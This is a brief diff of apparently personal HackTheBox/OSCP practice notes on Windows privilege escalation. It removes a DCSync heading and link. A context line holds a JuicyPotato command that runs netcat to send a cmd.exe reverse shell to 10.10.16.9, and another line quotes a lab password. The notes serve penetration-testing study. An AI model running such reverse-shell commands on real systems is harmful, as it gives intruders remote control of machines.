@@ -6,9 +6,6 @@
 .\JuicyPotato.exe -t * -p c:\windows\system32\cmd.exe -a "/c c:\temp\nc.exe 10.10.16.9 80 -e cmd.exe" -l 1337
 ````
 
-# DCSync Attack
-https://github.com/A1vinSmith/OSCP-PWK/tree/master/HackTheBox/Windows/Forest#life-saver-ntlmrelayxpy-since-none-of-them-working
-
 # Su administrator with password
 It's bizarre. `su - root pw:Welcome1!` in linux. But have to do another shell for windows
 ```
